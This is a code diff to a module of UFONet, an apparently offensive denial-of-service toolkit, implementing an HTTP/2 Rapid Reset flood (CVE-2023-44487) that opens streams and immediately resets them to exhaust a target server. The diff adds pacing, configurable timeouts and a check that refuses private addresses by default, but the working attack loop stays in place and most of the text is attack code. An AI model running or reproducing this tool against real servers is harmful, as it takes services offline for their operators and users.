@@ -12,6 +12,7 @@ Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 from core._target import target_host_port
 import sys, socket, ssl, struct, random
 from urllib.parse import urlparse
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 
 # UFONet HTTP/2 Rapid Reset (FLASHBANG) - CVE-2023-44487
 # opens many HEADERS frames then immediately sends RST_STREAM, exhausting backend resources
@@ -45,7 +46,9 @@ def _hpack_get_minimal(authority):
         return method_get + scheme_https + path_root
     return method_get + scheme_https + path_root + name + auth_len_h + auth_bytes
 
-def flashbangize(target_host, target_port, rounds):
+def flashbangize(target_host, target_port, rounds, cfg=None):
+    if cfg is None:
+        cfg = AttackConfig()
     n=0
     try:
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
@@ -54,9 +57,10 @@ def flashbangize(target_host, target_port, rounds):
         ctx.set_alpn_protocols(['h2'])
         for x in range(int(rounds)):
             n += 1
+            cfg.pace()
             try:
                 raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                raw.settimeout(8)
+                raw.settimeout(cfg.connect_timeout(8))
                 raw.connect((target_host, target_port))
                 sock = ctx.wrap_socket(raw, server_hostname=target_host)
                 if sock.selected_alpn_protocol() != 'h2':
@@ -83,7 +87,8 @@ def flashbangize(target_host, target_port, rounds):
         print("[Error] [AI] [FLASHBANG] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class RAPIDRESET(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] HTTP/2 Rapid Reset (FLASHBANG) is ready to fire: [", rounds, "pulses ]")
         port = 443
         target, port = target_host_port(target)
@@ -96,9 +101,10 @@ class RAPIDRESET(object):
             except Exception:
                 pass
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            ip = target
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [FLASHBANG] " + str(_gate))
+            return
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [FLASHBANG] Targeting 'localhost' -> [OK!]\n")
-        flashbangize(target, port, rounds)
+        flashbangize(ip, port, rounds, cfg)
